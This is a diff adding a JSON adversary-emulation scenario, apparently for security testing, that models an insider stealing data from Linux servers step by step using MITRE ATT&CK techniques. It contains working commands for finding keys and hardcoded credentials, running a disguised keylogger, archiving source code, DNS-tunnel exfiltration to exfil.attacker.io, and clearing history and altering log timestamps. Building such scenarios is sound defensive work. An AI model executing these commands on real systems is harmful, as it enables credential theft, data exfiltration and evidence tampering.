@@ -1,0 +1,116 @@
+{
+  "scenario_name": "Insider Threat: Privileged Account Abuse for Data Theft",
+  "description": "A malicious insider abuses legitimate local account access on Linux systems to perform internal reconnaissance, steal credentials, exfiltrate sensitive IP, and cover tracks before leaving the organization.",
+  "steps": [
+    {
+      "step": 1,
+      "tactic": "Initial Access",
+      "description": "Use legitimate local account credentials to access internal Linux servers via external VPN during off-hours to avoid detection.",
+      "technique": "T1078.003 - Local Accounts",
+      "parameters": {
+        "username": "jsmith",
+        "auth_method": "SSH with password + VPN token",
+        "target": "dev-linux01.corp.internal",
+        "access_time": "off-hours (02:00 local time)",
+        "note": "legitimate credentials used to avoid initial detection"
+      }
+    },
+    {
+      "step": 2,
+      "tactic": "Discovery",
+      "description": "Enumerate file system structure to locate valuable intellectual property, source code repositories, and database connection strings.",
+      "technique": "T1083 - File and Directory Discovery",
+      "parameters": {
+        "commands": [
+          "find /opt /srv /data -name '*.sql' -o -name '*.conf' -o -name '*.env' 2>/dev/null",
+          "find /home -name '*.pem' -o -name 'id_rsa' 2>/dev/null",
+          "ls -laR /var/www/ /srv/apps/"
+        ],
+        "targets": [
+          "/opt/",
+          "/srv/",
+          "/data/",
+          "/home/",
+          "/var/www/"
+        ]
+      }
+    },
+    {
+      "step": 3,
+      "tactic": "Credential Access",
+      "description": "Search configuration files, scripts, and environment files for hardcoded credentials to access additional systems and databases.",
+      "technique": "T1552.001 - Credentials In Files",
+      "parameters": {
+        "commands": [
+          "grep -rn 'password|passwd|secret|token|api_key' /opt/ /srv/ /etc/ 2>/dev/null",
+          "find / -name '.env' -o -name 'config.ini' 2>/dev/null | xargs grep -l 'password'"
+        ],
+        "found_credentials": [
+          "DB_PASSWORD in /srv/app/.env",
+          "AWS_SECRET_KEY in /opt/deploy/config.ini"
+        ]
+      }
+    },
+    {
+      "step": 4,
+      "tactic": "Collection",
+      "description": "Deploy a keylogger to capture credentials and sensitive input from other logged-in users sharing the system.",
+      "technique": "T1056.001 - Keylogging",
+      "parameters": {
+        "keylogger_binary": "/tmp/.xinput_helper",
+        "command": "/tmp/.xinput_helper -o /tmp/.klog &",
+        "log_file": "/tmp/.klog",
+        "capture_targets": [
+          "sudo passwords",
+          "SSH passphrases",
+          "database login inputs"
+        ]
+      }
+    },
+    {
+      "step": 5,
+      "tactic": "Collection",
+      "description": "Archive source code, database dumps, and proprietary configuration files into a password-protected archive for exfiltration.",
+      "technique": "T1560.001 - Archive via Utility",
+      "parameters": {
+        "command": "zip -r -P Exf1l2024 /tmp/.pkg.zip /opt/src/ /srv/db_backups/ /etc/app/",
+        "archive_path": "/tmp/.pkg.zip",
+        "password": "Exf1l2024",
+        "targets": [
+          "/opt/src/",
+          "/srv/db_backups/",
+          "/etc/app/"
+        ]
+      }
+    },
+    {
+      "step": 6,
+      "tactic": "Exfiltration",
+      "description": "Exfiltrate the encrypted archive via DNS tunneling to bypass DLP controls that inspect HTTP/HTTPS traffic.",
+      "technique": "T1048.001 - Exfiltration Over Symmetric Encrypted Non-C2 Protocol",
+      "parameters": {
+        "tool": "iodine",
+        "command": "iodine -f -P password exfil.attacker.io",
+        "dns_server": "exfil.attacker.io",
+        "data": "/tmp/.pkg.zip",
+        "tunnel_protocol": "DNS (UDP/53)",
+        "rationale": "DNS traffic rarely blocked or deeply inspected by DLP solutions"
+      }
+    },
+    {
+      "step": 7,
+      "tactic": "Defense Evasion",
+      "description": "Remove temporary files, clear command history, and manipulate log timestamps to eliminate evidence of insider activity.",
+      "technique": "T1070.003 - Clear Command History",
+      "parameters": {
+        "commands": [
+          "history -c",
+          "cat /dev/null > ~/.bash_history",
+          "rm -f /tmp/.pkg.zip /tmp/.klog /tmp/.xinput_helper",
+          "touch -t 202301010000 /var/log/auth.log"
+        ],
+        "note": "touch command alters log file timestamps to disrupt forensic timeline correlation"
+      }
+    }
+  ]
+}
